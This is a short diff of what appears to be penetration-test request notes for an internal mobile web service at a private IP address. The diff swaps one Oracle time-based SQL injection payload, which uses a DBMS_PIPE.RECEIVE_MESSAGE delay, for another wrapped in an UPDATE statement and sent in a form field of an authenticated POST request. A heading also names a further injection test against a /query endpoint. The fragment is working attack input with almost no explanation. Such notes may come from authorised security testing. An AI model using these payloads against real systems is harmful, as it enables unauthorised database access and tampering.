@@ -20,8 +20,7 @@ Host: 10.30.132.82:8081
 Authorization: Bearer <JWT>
 Content-Type: application/x-www-form-urlencoded
 
-data={"textId":"DECLARE+r+NUMBER;+BEGIN+r:=DBMS_PIPE.RECEIVE_MESSAGE('a',5);+END;","functionType":"1","dataExcute":"1"}&isSecurity=0
-
+data={"textId":"UPDATE+SYSTEM_PARAMETER+SET+VALUE=VALUE+WHERE+1=(SELECT+DBMS_PIPE.RECEIVE_MESSAGE('a',5)+FROM+dual)"}&isSecurity=0
 
 ### INJ-01 — /query  (AUTH = session web, khong phai JWT)
 POST http://10.30.132.82:8081/ServiceMobile_V02/resources/query HTTP/1.1
